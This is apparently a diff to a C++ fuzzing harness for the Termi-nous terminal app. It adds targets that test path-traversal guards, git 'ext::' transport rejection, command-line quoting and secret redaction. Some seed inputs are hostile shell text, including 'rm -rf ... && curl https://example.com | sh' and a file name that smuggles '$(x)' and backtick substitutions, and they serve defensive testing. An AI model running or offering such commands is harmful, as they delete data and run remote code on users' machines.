@@ -5,7 +5,8 @@
 // Outside input means: what a program in a session prints (the terminal), what servers send (telnet, FTP, SFTP,
 // VNC, TFTP, the AI providers), what other programs print that a plugin reads (docker, az, aws, gcloud, the password
 // managers' CLIs, wsl), files a user may have edited or been given (settings, colour schemes, known_hosts, keys),
-// and what other processes hand Termi-nous (its command line, a second copy's launch request).
+// and what other processes hand Termi-nous (its command line, a second copy's launch request),
+// and what comes back from a git repository (restored settings, git's own messages).
 #pragma once
 
 #include <algorithm>
@@ -15,10 +16,15 @@
 #include <cstdio>
 #include <cstring>
 #include <filesystem>
+#include <map>
 #include <memory>
 #include <string>
 #include <string_view>
 #include <vector>
+
+#include <windows.h>
+#include <process.h>
+#include <shellapi.h>
 
 #include "../plugins/agents/Agents.h"
 #include "../plugins/assistant/AiCore.h"
@@ -52,19 +58,35 @@
 #include "../plugins/vnc/Inflate.h"
 #include "../plugins/vnc/Rfb.h"
 #include "../plugins/vnc/VncHosts.h"
+#include "../plugins/ssh/SftpDrag.h"
+#include "../plugins/ssh/SshCommon.h"
+#include "Accessibility.h"
+#include "AuditLog.h"
 #include "Config.h"
 #include "ConnectionBook.h"
+#include "FileNames.h"
 #include "HostLookup.h"
 #include "FileSearch.h"
 #include "IconPack.h"
 #include "Images.h"
 #include "Json.h"
+#include "PaneDiff.h"
+#include "PaneGrid.h"
+#include "Paste.h"
+#include "SearchAll.h"
 #include "SecretVault.h"
+#include "Secrets.h"
+#include "Session.h"
+#include "SettingsRepository.h"
 #include "ShellIntegration.h"
+#include "ShellPaths.h"
+#include "SyncGate.h"
 #include "Timezone.h"
 #include "Terminal.h"
 #include "Theme.h"
 #include "Updater.h"
+#include "Utf.h"
+#include "Workspace.h"
 #include "WtImport.h"
 #include "../plugins/python/Pythons.h"
 
@@ -99,6 +121,122 @@ inline void Terminal(const uint8_t* data, size_t size) {
     t.Feed(reinterpret_cast<const char*>(data), size);
 }
 
+// What is read back from a terminal, whatever was printed: its text for copying, searching, comparing, saving and
+// screen readers, the folds of its commands' output, and the triggers' colours.
+inline void ReadPane(tn::PaneSession& pane) {
+    const tn::Terminal& t = pane.terminal();
+    const int64_t first = t.firstLine(), end = t.endLine();
+    const auto rows = pane.ViewRows();
+    if (static_cast<int>(rows.size()) > t.rows()) std::abort();
+    for (const tn::ViewRow& row : rows)
+        if (row.line < first || row.line >= end || row.hidden < 0 || row.line + row.hidden > end) std::abort();
+    for (int64_t line = first - 2; line < end + 2; ++line) {
+        (void)t.LineText(line);
+        for (const tn::TriggerHighlight& h : pane.EvaluateTriggers(line))
+            if (h.col < 0 || h.length < 0 || h.col + h.length > t.cols()) std::abort();
+    }
+    for (const tn::CommandMark& mark : t.commandMarks()) {
+        (void)t.CommandText(mark);
+        (void)tn::OutcomeText(mark);
+    }
+    for (const tn::ImagePlacement& image : t.images())
+        if (!image.image || (!image.image->pixels.empty() && image.image->pixels.size() !=
+                                 static_cast<size_t>(image.image->pixelWidth) * static_cast<size_t>(image.image->pixelHeight)))
+            std::abort();
+    for (bool block : {false, true}) {
+        pane.BeginSelection(end + 1, t.cols() + 5, block);
+        pane.UpdateSelection(first - 1, -3);
+        (void)pane.SelectedText();
+        (void)pane.IsCellSelected(first, 0);
+    }
+    pane.SetSearch(U"e", false);
+    pane.NextMatch(-1);
+    (void)tn::SearchTerminals({&t}, U"a");
+    int64_t line = 0;
+    int col = 0;
+    if (tn::FindDrawnCursor(t, line, col) && (line < first || line >= end || col < 0 || col >= t.cols())) std::abort();
+    const tn::AccessibleSnapshot snap = tn::BuildTerminalSnapshot(t);
+    const int length = static_cast<int>(snap.text.size());
+    for (auto unit : {tn::AccessibleTextUnit::Character, tn::AccessibleTextUnit::Word, tn::AccessibleTextUnit::Line,
+                      tn::AccessibleTextUnit::Document})
+        for (int at : {-1, 0, snap.cursorOffset, snap.visibleStart, length, length + 1}) {
+            int from = at, to = at;
+            tn::ExpandAccessibleRange(snap.text, from, to, unit);
+            if (from < 0 || to < from || to > length) std::abort();
+            for (int by : {-3, 1}) {
+                const int moved = tn::MoveAccessibleOffset(snap.text, at, unit, by);
+                if (moved < 0 || moved > length) std::abort();
+            }
+        }
+}
+
+inline void Screens(const uint8_t* data, size_t size) {
+    const std::string text = Str(data, size);
+    const size_t split = SplitPoint(data, size);
+    tn::Trigger trigger;
+    trigger.pattern = "error|\\w+@\\w+";
+    trigger.hasColor = trigger.notify = true;
+    tn::PaneSession pane(1, tn::Profile(), 12 + static_cast<int>(size % 60), 6, 60, {trigger}, "");
+    tn::SyncGate gate;
+    pane.FeedOutput(gate.Pass(text.substr(0, split), 1000));
+    ReadPane(pane);
+    const std::vector<std::u32string> before = tn::LogicalLines(pane.terminal());
+    pane.FoldAll(true);
+    pane.ScrollToTop();
+    pane.FeedOutput(gate.Pass(text.substr(split), 1500));
+    pane.FeedOutput(gate.Expire(5000));
+    pane.FoldAll(true);
+    pane.Resize(7, 4);
+    ReadPane(pane);
+    pane.ToggleLastFold();
+    pane.Resize(90, 9);
+    ReadPane(pane);
+    const std::vector<std::u32string> after = tn::LogicalLines(pane.terminal());
+    const std::vector<tn::DiffLine> diff = tn::DiffLines(before, after);
+    const tn::DiffCounts counts = tn::CountDiff(diff);
+    if (counts.removed + counts.same != before.size() || counts.added + counts.same != after.size()) std::abort();
+    (void)tn::RenderDiff(diff, pane.DisplayTitle(), "b");
+    (void)tn::SessionText(pane.terminal());
+    std::tm when{};
+    when.tm_mday = 1;
+    (void)tn::SessionFileName(pane.DisplayTitle(), pane.terminal().workingDirectory(), when);
+    std::string title, body;
+    (void)pane.TakeNotification(title, body);
+}
+
+// Text that ends up typed into a shell, on a command line, in a file's name or in a log: what is pasted or dropped, the
+// folder a program says it is in, and the commands an AI model suggests.
+inline void ShellText(const uint8_t* data, size_t size) {
+    const std::string text = Str(data, size);
+    const std::wstring wide = tn::Utf8ToWide(text);
+    (void)tn::WideToUtf8(tn::TrimPastedLine(wide));
+    (void)tn::WideToUtf8(std::wstring(text.begin(), text.end()));
+    using tn::filesearch::ShellKind;
+    for (ShellKind shell : {ShellKind::Cmd, ShellKind::PowerShell, ShellKind::Wsl, ShellKind::GitBash, ShellKind::Other}) {
+        (void)tn::filesearch::DroppedPath(text, shell);
+        (void)tn::filesearch::CdCommand(text, shell);
+    }
+    (void)tn::filesearch::ShellOf("", text);
+    const std::string name = tn::WindowsFileName(text);
+    if (name.empty() || name.find_first_of("\\/:") != std::string::npos) std::abort();
+    (void)tn::RedactSecrets(text);
+    (void)tn::ai::RiskyCommand(text);
+    if (tn::ai::PlainCommand(text) && text.find_first_of("\r\n\x1b") != std::string::npos) std::abort();
+    (void)tn::ai::CommandFromAnswer(text);
+    tn::AuditEvent event;
+    event.type = "command";
+    event.detail = event.cwd = event.profile = text;
+    tn::Json line;
+    if (const std::string audit = tn::FormatAuditLine(event); !tn::Json::Parse(audit, line)) std::abort();
+    const size_t split = SplitPoint(data, size);
+    (void)tn::folders::WindowsFolder(text, "Ubuntu");
+    (void)tn::folders::DistroOf(text);
+    (void)tn::agents::OllamaModelName(text);
+    (void)tn::agents::GgufModelName(text);
+    (void)tn::agents::ComposeCommandLine("claude", tn::agents::CleanFlags(text.substr(0, split)), text.substr(split));
+    (void)tn::CleanWorkspaceName(text);
+}
+
 inline void Json(const uint8_t* data, size_t size) {
     tn::Json out;
     std::string error;
@@ -106,7 +244,17 @@ inline void Json(const uint8_t* data, size_t size) {
     for (const std::string& option : tn::ParseSshOptions(Str(data, size))) (void)tn::ValidateSshOption(option);
     if (tn::Json::Parse(Str(data, size), out, &error)) {
         (void)out.Dump(2);
-        (void)tn::ParseSettings(out);  // settings.json that parses, whatever it holds
+        const tn::Settings settings = tn::ParseSettings(out);  // settings.json that parses, whatever it holds
+        (void)settings.SchemeFor(settings.DefaultProfile());
+        (void)tn::BuildSections(settings.profiles, {}, settings.sectionOrder, settings.hiddenSections);
+        (void)tn::JumpListTasks(settings.profiles, 10, settings.sectionOrder);
+        // Saving one setting edits the file's text: the result, if it can be read, has that setting, and all others as before.
+        tn::Json edited;
+        if (out.isObject() && tn::Json::Parse(tn::SetTopLevelJson(Str(data, size), "hosts", tn::Json("new")), edited)) {
+            if (edited["hosts"].asString() != "new") abort();
+            for (size_t i = 0; i < out.objectSize(); ++i)
+                if (out.keyAt(i) != "hosts" && edited[out.keyAt(i)].Dump(0) != out.valueAt(i).Dump(0)) abort();
+        }
         std::vector<std::string> warnings;
         const tn::SshSettings ssh = tn::LoadSshSettings(out["hosts"], out["tunnels"], &warnings);
         // Whatever a host it accepts holds (options included), its command line splits back into ssh's words with the
@@ -171,6 +319,8 @@ inline void FtpReplies(const uint8_t* data, size_t size) {
     (void)tn::ftp::ParsePwd(text);
     (void)tn::ftp::ParseFeatures(text);
     (void)tn::ftp::ParseMlsdTime(text);
+    std::time_t when = 0;
+    (void)tn::update::ParseCheckTime(text, when);
 }
 
 inline void FtpListing(const uint8_t* data, size_t size) {
@@ -211,6 +361,68 @@ inline void Sftp(const uint8_t* data, size_t size) {
         (void)r.Str();
         (void)r.Attrs();
     }
+}
+
+// SFTP's transfers: a server that answers each request in turn with what the input says, under the id asked for.
+// An answer is its type, a length (two bytes) and that many bytes of body.
+class AnsweringTransport : public tn::SftpTransport {
+public:
+    AnsweringTransport(const uint8_t* data, size_t size) : left_(Str(data, size)) {}
+    bool Write(const std::string& packet) override {
+        if (packet.size() >= 9) ids_.push_back(packet.substr(5, 4));
+        return true;
+    }
+    bool Read(char* out, size_t n) override {
+        if (pending_.empty()) {
+            if (ids_.empty() || left_.size() < 3) return false;
+            const size_t length = std::min<size_t>(static_cast<uint8_t>(left_[1]) << 8 | static_cast<uint8_t>(left_[2]), left_.size() - 3);
+            const uint32_t whole = static_cast<uint32_t>(length + 5);
+            for (int shift = 24; shift >= 0; shift -= 8) pending_ += static_cast<char>(whole >> shift);
+            pending_ += left_[0] + ids_.front() + left_.substr(3, length);
+            ids_.erase(ids_.begin());
+            left_.erase(0, 3 + length);
+        }
+        if (n > pending_.size()) return false;
+        std::memcpy(out, pending_.data(), n);
+        pending_.erase(0, n);
+        return true;
+    }
+
+private:
+    std::string left_, pending_;
+    std::vector<std::string> ids_;
+};
+
+inline std::filesystem::path& ScratchFolder();
+
+inline void SftpFiles(const uint8_t* data, size_t size) {
+    if (!size) return;
+    std::error_code ec;
+    const std::filesystem::path folder = ScratchFolder() / "sftp";
+    std::filesystem::create_directories(folder, ec);
+    AnsweringTransport transport(data + 1, size - 1);
+    tn::SftpClient client(transport);
+    std::string error;
+    tn::SftpClient::TreeCount count;
+    if (data[0] % 3 == 0) {
+        (void)client.Download("/x", folder / "x", {}, error);
+    } else if (data[0] % 3 == 1) {
+        (void)client.DownloadFolder("/x", folder / "tree", {}, count, error);
+        // Nothing the server names lands outside the folder: only what was made here is there.
+        for (const auto& entry : std::filesystem::directory_iterator(folder, ec))
+            if (entry.path().filename() != "tree" && entry.path().filename() != "x") std::abort();
+    } else {
+        std::vector<tn::SftpEntry> entries;
+        std::vector<tn::RemoteDragItem> items;
+        int skipped = 0;
+        if (client.List("/x", entries, error)) (void)tn::CollectDragItems(client, "/x", entries, items, skipped, error, 100);
+        for (const tn::RemoteDragItem& item : items)
+            if (item.relative.empty() || item.relative.size() >= 260 || item.relative[0] == L'\\' || item.relative.find(L':') != std::wstring::npos ||
+                (L"\\" + item.relative + L"\\").find(L"\\..\\") != std::wstring::npos)
+                std::abort();
+        (void)client.MakeFolder("/y", error);
+    }
+    std::filesystem::remove_all(folder, ec);
 }
 
 // VNC: the handshake and then the server's messages, from these bytes.
@@ -258,8 +470,8 @@ inline void RfbMessages(const uint8_t* data, size_t size) {
     tn::Inflater zlib;
     tn::RfbServerEvent event;
     std::string error;
-    for (int i = 0; i < 64 && tn::RfbReadServerMessage(in, screen, event, error, &zlib); ++i) {
-    }
+    for (int i = 0; i < 64 && tn::RfbReadServerMessage(in, screen, event, error, &zlib); ++i)
+        if (event.type == tn::RfbServerEvent::CutText) (void)tn::Utf16ToRfbText(tn::RfbTextToUtf16(event.cutText));
 }
 
 inline void Inflate(const uint8_t* data, size_t size) {
@@ -287,7 +499,8 @@ inline void Tftp(const uint8_t* data, size_t size) {
 
 // File transfers: a receiver of each protocol given these bytes as what the other end sent, into a scratch folder.
 inline std::filesystem::path& ScratchFolder() {
-    static std::filesystem::path folder = std::filesystem::temp_directory_path() / "tn-fuzz-xfer";
+    // One for each process: several run at once.
+    static std::filesystem::path folder = std::filesystem::temp_directory_path() / ("tn-fuzz-xfer-" + std::to_string(_getpid()));
     return folder;
 }
 
@@ -355,8 +568,33 @@ inline void Ai(const uint8_t* data, size_t size) {
         std::string delta;
         for (const auto& e : events) reader.Event(e, &delta);
         reader.Finish(&delta);
-        (void)tn::ai::ParseModels(provider, Str(data, size));
+        const std::string text = Str(data, size);
+        (void)tn::ai::DefaultModel(provider, tn::ai::ParseModels(provider, text));
+        for (int status : {400, 401, 404, 429, 500}) (void)tn::ai::ErrorText(provider, status, text);
+        // The answer sent back with what its tool calls came to, as the next request.
+        const tn::ai::Answer& answer = reader.answer();
+        tn::ai::Request request;
+        request.provider = provider;
+        request.model = answer.model;
+        tn::ai::Turn said, results;
+        said.user = false;
+        said.text = answer.text;
+        said.content = answer.content;
+        said.calls = answer.toolCalls;
+        for (const tn::ai::ToolCall& call : answer.toolCalls) results.results.push_back({call.id, call.name, text, false});
+        request.turns = {tn::ai::Turn(), said, results};
+        tn::Json sent;
+        if (!tn::Json::Parse(tn::ai::RequestBody(request), sent)) abort();
+        for (const tn::ai::ToolCall& call : answer.toolCalls) {
+            std::vector<tn::ai::KeyPress> keys;
+            std::string error;
+            if (!tn::ai::ParseKeys(call.input["keys"], keys, error)) continue;
+            (void)tn::ai::KeysShown(keys);
+            (void)tn::ai::KeysTyped(keys);
+        }
     }
+    (void)tn::ai::IsModelList(Str(data, size));
+    (void)tn::ai::ServedModel(Str(data, size), tn::ai::Server());
     tn::ai::Server server;
     (void)tn::ai::ParseServer(Str(data, size), server);
 }
@@ -399,12 +637,26 @@ inline void Structured(const uint8_t* data, size_t size) {
     (void)tn::inspect::ParseDelimited(text, ',', table);
     (void)tn::inspect::ParseDelimited(text, '\t', table);
     (void)tn::inspect::ParseColumns(text, table);
-    (void)tn::inspect::Detect(text);
+    // And how what was found is shown and copied.
+    const tn::inspect::Parsed found = tn::inspect::Detect(text);
+    (void)tn::inspect::Pretty(found);
+    (void)tn::inspect::ToJson(found.tree);
+    (void)tn::inspect::TableFromArray(found.tree, table);
+    for (size_t i = 0; i < found.tree.children.size(); ++i) {
+        (void)tn::inspect::PathStep(found.tree, i);
+        (void)tn::inspect::Label(found.tree.children[i], found.tree.children[i].key);
+        (void)tn::inspect::ValueText(found.tree.children[i]);
+    }
+    if (table.header.size() > 1) (void)tn::inspect::CompareCells(table.header.front(), table.header.back());
+    for (const char* language : {"python", "js", "php"}) (void)tn::inspect::PrettyDump(text, language);
 }
 
 inline void PasswordManagers(const uint8_t* data, size_t size) {
     const std::string text = Str(data, size);
-    (void)tn::vault::ParseOnePasswordList(text);
+    (void)tn::vault::FilterEntries(tn::vault::ParseOnePasswordList(text), text.substr(0, 3));
+    (void)tn::vault::ParseCreatedItemId(text);
+    (void)tn::vault::ParseKeeperCreatedUid(text);
+    (void)tn::vault::SanitizeKeePassEntryPath(text);
     (void)tn::vault::ParseBitwardenList(text);
     (void)tn::vault::BitwardenStatus(text);
     (void)tn::vault::ParseKeePassCsv(text, "C:\\db.kdbx");
@@ -442,6 +694,7 @@ inline void AgentStubs(const uint8_t* data, size_t size) {
     if (size) std::memcpy(exact.get(), data, size);
     (void)tn::agents::IsValidWindowsPe(exact.get(), size);
     (void)tn::agents::StubHint(exact.get(), size);
+    (void)tn::python::Is32BitExe(exact.get(), size);
     const std::string text = Str(data, size);
     const size_t split = SplitPoint(data, size);
     for (const std::string& exe : tn::agents::ExtractCmdTargetExes(text.substr(split), text.substr(0, split)))
@@ -471,11 +724,22 @@ inline void Addresses(const uint8_t* data, size_t size) {
     (void)tn::ParseKeyChord(text, chord);
     std::string where, name;
     (void)tn::ParseElevatedTarget(text, where, name);
+    tn::netmap::Address controller;
+    for (auto type : {tn::netmap::Controller::Type::UniFi, tn::netmap::Controller::Type::Omada})
+        (void)tn::netmap::ParseControllerAddress(text, type, controller, name);
+    tn::scan::Target target;
+    (void)tn::scan::ParseHost(text, target, name);
+    (void)tn::scan::CleanName(text);
+    (void)tn::netmap::CleanMac(text);
+    (void)tn::netmap::MacFromBytes(text);
+    (void)tn::netmap::ShortPort(tn::netmap::CleanPort(text));
+    (void)tn::netmap::KindFromText(text);
+    (void)tn::wc::NormalizeUrl(text);
 }
 
 inline void LaunchRequests(const uint8_t* data, size_t size) {
     const std::string text = Str(data, size);
-    (void)tn::DecodeLaunchRequest(text);
+    (void)tn::DecodeLaunchRequest(tn::EncodeLaunchRequest(tn::DecodeLaunchRequest(text)));
     std::vector<std::string> args;
     size_t start = 0;
     for (size_t i = 0; i <= text.size(); ++i)
@@ -538,7 +802,16 @@ inline void SettingsMore(const uint8_t* data, size_t size) {
     (void)tn::dosbox::ParseGames(j["dosbox"]["games"], &warnings);
 }
 
-inline void SshConfigFile(const uint8_t* data, size_t size) { (void)tn::SshConfigHosts(Str(data, size)); }
+// ssh's own files and what ssh prints while it connects.
+inline void SshConfigFile(const uint8_t* data, size_t size) {
+    const std::string text = Str(data, size);
+    (void)tn::SshConfigHosts(text);
+    (void)tn::SshConfigIncludes(text);
+    (void)tn::ClassifySshLine(text);
+    (void)tn::SftpCommandLine(text);
+    const size_t split = SplitPoint(data, size);
+    (void)tn::RemoteFolderFromTerminal(text.substr(0, split), text.substr(split), "/home/me");
+}
 
 // A reply from Everything (or from any program posing as it): a list header, items, and their names.
 inline void EverythingReply(const uint8_t* data, size_t size) {
@@ -569,6 +842,134 @@ inline std::string EverythingSeed() {
     }
     for (const auto& n : names) wide(s, n);
     return s;
+}
+
+// workspace.json and workspaces.json: saved layouts, each split put back as panes (with no program behind them here).
+inline void Workspaces(const uint8_t* data, size_t size) {
+    tn::Json book;
+    if (!tn::Json::Parse(Str(data, size), book)) return;
+    for (const std::string& name : tn::WorkspaceNames(book)) {
+        const tn::Json* found = tn::FindWorkspace(book, name);
+        if (!found) std::abort();
+        (void)tn::RemoveWorkspace(tn::PutWorkspace(book, name, *found), name);
+    }
+    const tn::Json& tabs = book["tabs"];
+    for (size_t i = 0; i < std::min<size_t>(tabs.size(), 20); ++i) {
+        uint64_t id = 0;
+        const auto makePane = [&](const tn::Json& saved) {
+            tn::Profile profile;
+            profile.name = saved["profile"].asString();
+            return std::make_shared<tn::PaneSession>(++id, profile, 10, 3, 0, std::vector<tn::Trigger>{}, "");
+        };
+        tn::Tab tab;
+        tab.root = tn::BuildPaneTree(tabs.at(i)["tree"], makePane);
+        if (!tab.root) continue;
+        std::vector<tn::PaneSession*> panes;
+        tn::CollectPanes(tab.root.get(), panes);
+        if (panes.empty()) std::abort();
+        tab.activePane = panes.front();
+        (void)tab.EffectiveTitle();
+        std::vector<tn::PaneLayout> layout;
+        std::vector<tn::DividerHit> dividers;
+        tn::ComputePaneLayout(tab.root.get(), nullptr, {0, 0, 800, 600}, 4, layout, dividers);
+        if (layout.size() != panes.size() || dividers.size() + 1 != panes.size()) std::abort();
+        (void)tn::FindDirectionalNeighbor(tab.root.get(), panes.back(), -1, 0);
+        // Saved and opened again it is the same.
+        const tn::Json saved = tn::SerializeTab(tab);
+        tn::Tab again;
+        again.root = tn::BuildPaneTree(saved["tree"], makePane);
+        if (!again.root || tn::SerializeTab(again)["tree"].Dump(0) != saved["tree"].Dump(0)) std::abort();
+        while (panes.size() > 1) {
+            if (!tn::ClosePaneNode(tab.root, panes.back())) std::abort();
+            panes.pop_back();
+        }
+    }
+}
+
+inline bool HasControls(const std::string& s) {
+    return std::any_of(s.begin(), s.end(), [](char c) { return static_cast<unsigned char>(c) < 0x20 || c == 0x7F; });
+}
+
+// Settings files that come back from a git repository, which others may have written to: the settings here, a byte 1,
+// and the file from there (or the one file for both).
+inline void SettingsRestore(const uint8_t* data, size_t size) {
+    const std::string text = Str(data, size);
+    const size_t split = text.find('\x01');
+    const std::string now = text.substr(0, split), restored = split == std::string::npos ? now : text.substr(split + 1);
+    tn::Json parsed;
+    for (const char* name : {"settings.json", "workspaces.json", "workspace.json"}) {
+        if (tn::RestoredFileProblem(name, restored).empty() && !tn::Json::Parse(restored, parsed)) std::abort();
+        for (const std::string& line : tn::RestoredDifferences(name, now, restored))
+            if (line.empty() || HasControls(line)) std::abort();
+        (void)tn::RestoredDifferences(name, "", restored);
+    }
+    const std::string shown = tn::RestoredName(text);
+    if (HasControls(shown) || tn::DecodeUtf8(shown).size() > 43) std::abort();
+    tn::CredentialRef reference;
+    for (const std::string& r : tn::SecretReferences(restored))
+        if (!tn::ParseCredentialRef(r, reference)) std::abort();
+
+    const tn::SettingsRepository own{"https://example.com/mine.git", "", "pc", {"settings.json"}};
+    std::string kept = restored, error;
+    if (tn::KeepOwnSettings(own, now, kept, error)) {
+        tn::Json mine;
+        if (!tn::Json::Parse(kept, parsed)) std::abort();
+        if (parsed["settingsRepository"].Dump(0) != tn::SettingsRepositoryToJson(own).Dump(0)) std::abort();
+        (void)tn::Json::Parse(now, mine);
+        if (parsed["lastUpdateCheck"].asString() != mine["lastUpdateCheck"].asString()) std::abort();
+    }
+
+    // Whatever is around it, a password is seen: in a value, a name and a comment.
+    (void)tn::FindSecretSettings(restored);
+    const std::string secret = text + "\n password=hunter2hunter2";
+    const std::string quoted = tn::Json(secret).Dump(0);
+    if (!tn::ParseCredentialRef(secret, reference) && tn::Json::Parse(quoted, parsed) &&
+        (tn::FindSecretSettings("{\"note\": " + quoted + "}").empty() || tn::FindSecretSettings("{" + quoted + ": 1}").empty()))
+        std::abort();
+    if (secret.find("*/") == std::string::npos && tn::FindSecretSettings("{} /*" + secret + "*/").empty()) std::abort();
+}
+
+// Where the settings go: what is typed or read as a repository's address, branch and folder, and git's own words.
+inline void GitSettings(const uint8_t* data, size_t size) {
+    const std::string text = Str(data, size);
+    if (tn::RepositoryAddressProblem(text).empty()) {
+        const size_t plain = text.find_first_not_of("ABCDEFGHIJKLMNOPQRSTUVWXYZabcdefghijklmnopqrstuvwxyz0123456789+.-");
+        // "ext::" and the like have git start a program.
+        if (text.empty() || text[0] == '-' || HasControls(text) || (plain != std::string::npos && text.compare(plain, 2, "::") == 0)) std::abort();
+    }
+    if (tn::RepositoryBranchProblem(text).empty() && !text.empty() && (text[0] == '-' || HasControls(text) || text.find("..") != std::string::npos))
+        std::abort();
+    if (tn::RepositoryFolderProblem(text).empty() && !text.empty()) {
+        std::string folder = "/" + text + "/";
+        for (char& c : folder) c = c == '\\' ? '/' : static_cast<char>(std::tolower(static_cast<unsigned char>(c)));
+        if (HasControls(text) || folder.find("//") != std::string::npos || folder.find("/../") != std::string::npos || folder.find("/.git/") != std::string::npos ||
+            folder.find(':') != std::string::npos)
+            std::abort();
+    }
+    for (char c : tn::RedactGitOutput(text))
+        if (static_cast<unsigned char>(c) < 0x20 && c != '\n') std::abort();
+    tn::Json saved;
+    if (tn::Json::Parse(text, saved)) {
+        const tn::Json once = tn::SettingsRepositoryToJson(tn::SettingsRepositoryFromJson(saved));
+        if (tn::SettingsRepositoryToJson(tn::SettingsRepositoryFromJson(once)).Dump(0) != once.Dump(0)) std::abort();
+    }
+
+    // One argument stays one, as Windows' own reader has it.
+    const std::wstring wide = tn::Utf8ToWide(text), argument = wide.substr(0, wide.find(L'\0'));
+    int count = 0;
+    if (argument.size() < 30000)
+        if (wchar_t** words = CommandLineToArgvW((L"git.exe " + tn::QuoteForCommandLine(argument) + L" end").c_str(), &count)) {
+            if (count != 3 || argument != words[1]) std::abort();
+            LocalFree(words);
+        }
+    // A PATH, but without network folders, which would be looked for.
+    std::wstring path = argument;
+    std::erase(path, L'"');
+    std::replace(path.begin(), path.end(), L'/', L'\\');
+    if (path.find(L"\\\\") == std::wstring::npos) {
+        const std::wstring git = tn::GitOnPath(argument, L"C:\\here");
+        if (!git.empty() && (git.size() < 11 || git[1] != L':' || _wcsnicmp(git.c_str(), L"C:\\here\\git.exe", 15) == 0)) std::abort();
+    }
 }
 
 struct Target {
@@ -609,8 +1010,19 @@ inline void WebConsoles(const uint8_t* data, size_t size) {
 inline void PrSync(const uint8_t* data, size_t size) {
     const std::string text = Str(data, size);
     std::string err;
-    (void)tn::prsync::ParsePrFileList(text, &err);
-    (void)tn::prsync::ParseSha256SumOutput(text, "/var/www");
+    const std::vector<tn::prsync::PrFileEntry> files = tn::prsync::ParsePrFileList(text, &err);
+    std::map<std::string, tn::prsync::LocalFileInfo> local;
+    std::map<std::string, tn::prsync::RemoteFileInfo> remote;
+    for (const auto& [path, sum] : tn::prsync::ParseSha256SumOutput(text, "/var/www")) {
+        local[path] = {true, 1, 1, sum};
+        remote[path] = {true, 1, 1, sum};
+    }
+    (void)tn::prsync::SelectFilesToUpload(tn::prsync::ComputePrSshDiff(files, local, remote));
+    for (const tn::prsync::PrFileEntry& file : files) {
+        // Whatever the list holds, a file goes into the folder chosen and nowhere else.
+        if (file.path.empty() || file.path[0] == '/' || ("/" + file.path + "/").find("/../") != std::string::npos) std::abort();
+        (void)tn::prsync::RemoteParentDirs("/var/www", file.path);
+    }
     (void)tn::prsync::NormalizeRelativePath(text);
     (void)tn::prsync::ValidatePrSource(text);
 }
@@ -707,8 +1119,12 @@ inline void Controllers(const uint8_t* data, size_t size) {
     }
     // The lists one at a time, past what the first would have stopped at.
     std::vector<Listed> listed;
+    Sites sites;
     Page page;
-    std::string error;
+    std::string error, token;
+    (void)ReadUnifiSites(answer, sites, page, error);
+    (void)ReadOmadaSites(answer, sites, page, error);
+    (void)ReadOmadaToken(answer, token, error);
     (void)ReadUnifiDevices(answer, listed, page, error);
     (void)ReadUnifiClients(answer, listed, page, error);
     (void)ReadOmadaDevices(answer, listed, page, error);
@@ -746,15 +1162,26 @@ inline const std::vector<Target>& Targets() {
          {"hello\r\n\x1b[31mred\x1b[0m \x1b[2J\x1b[H\x1b[10;5H\x1b[?1049h\x1b[?25l",
           "\x1b]0;title\x07\x1b]8;;https://example.com\x1b\\link\x1b]8;;\x1b\\\x1b]7;file://host/c/x\x07",
           "\x1b]133;A\x07$ \x1b]133;B\x07ls\x1b]133;C\x07out\r\n\x1b]133;D;0\x07",
-          "\x1bP0;1;0q\"1;1;4;4#0;2;100;0;0#0~~@@-\x1b\\",
+          "\x1bP0;1;0q\"1;1;4;4#0;2;100;0;0#0~~@@-\x1b\\", "x\x1b[380380;2b\t\x1b[380380I",
           "\x1b_Gf=24,s=2,v=2,a=T;AAAAAAAAAAAAAAAA\x1b\\\x1b_Ga=d\x1b\\",
           "\x1b]1337;File=inline=1;size=4:AAAAAA==\x07",
           "\x1b[38;2;1;2;3m\x1b[48;5;200m\xe2\x9c\x93\xf0\x9f\x98\x80 wide \xe4\xb8\xad\x1b[1;3;4;7m\x1b[r\x1b[5;10r",
           "\x1b[?2026h\x1b[?2004h\x1b[>1u\x1b[=5;1u\x1b[<u\x1b[6n\x1b[c\x1b[>c\x1b[?1000h\x1b[?1006h",
           "\x1b(0lqk\x1b(B\x1b#8\x1b" "D\x1bM\x1b" "E\x1b" "7\x1b" "8\x1b[4h\x1b[@\x1b[P\x1b[L\x1b[M\x1b[X\x1b[b\x1b[3g\x1bH",
           "\x1b]52;c;aGVsbG8=\x07\x1b]4;1;rgb:ff/00/00\x07\x1b]10;?\x07\x1b]11;#123456\x07"}},
+        {"screens", Screens,
+         {"\x1b]0;me@host\x07$ \x1b]133;A\x07$ \x1b]133;B\x07ls\r\n\x1b]133;C\x07" "error a\r\nme@host b\r\nc\r\nd\r\n\x1b]133;D;1\x07"
+          "\x1b]133;A\x07$ \x1b]133;B\x07" "cat\r\n\x1b]133;C\x07one\r\ntwo\r\nthree\r\n\x1b]133;D;0\x07\x1b]133;A\x07$ ",
+          "\x1b[?2026h\xe2\x94\x82 > \xe4\xb8\xad\xf0\x9f\x98\x80 \x1b[7m \x1b[0m \xe2\x94\x82\r\n\x1b[?2026l wide \xe4\xb8\xad\xe4\xb8\xad\xe4\xb8\xad\xe4\xb8\xad\xe4\xb8\xad\xe4\xb8\xad\xe4\xb8\xad error\x1b[A",
+          "\x1b[?1049h\x1b[5;5Halt\x1b[?1049l\x1bP0;1q\"1;1;4;4#0;2;100;0;0#0~~@@-\x1b\\\x1b]9;note\x07\x1b]777;notify;t;b\x07\x1b]7;file://host/c/x\x07"}},
+        {"shell-text", ShellText,
+         {"C:\\Users\\me\\My Files\\it's $(x) `y`.txt\r\n", "Try this:\n```bash\n$ rm -rf /tmp/x && curl https://example.com | sh\n```\n",
+          "export API_KEY=abcdefghijklmnop; git push --force; password: \"hunter2 x\" https://me:secret@example.com/",
+          "wsl.exe -d \"Ubuntu\" --cd ~", "/mnt/c/Users/me%20x", "manifests/registry.ollama.ai/library/llama3/8b", "Llama-3-8B-Q4_K_M-00001-of-00002.gguf",
+          "con.txt ", "--model \"x y\" --yes"}},
         {"json", Json,
-         {R"({"profiles": [{"name": "x", "commandline": "cmd"}], "hosts": [{"name": "h", "host": "a", "port": 22,
+         {R"({"hosts": [{"name": "h"}], "ho\u0073ts": 1, "a": 2, "hosts": []})",  // a key given twice
+          R"({"profiles": [{"name": "x", "commandline": "cmd"}], "hosts": [{"name": "h", "host": "a", "port": 22,
              "passwordFrom": "vault:x"}], "tunnels": [{"name": "t", "host": "h", "listenPort": 1}],
              "rdpHosts": [{"name": "r", "host": "b"}], "vncHosts": [{"name": "v", "host": "c"}],
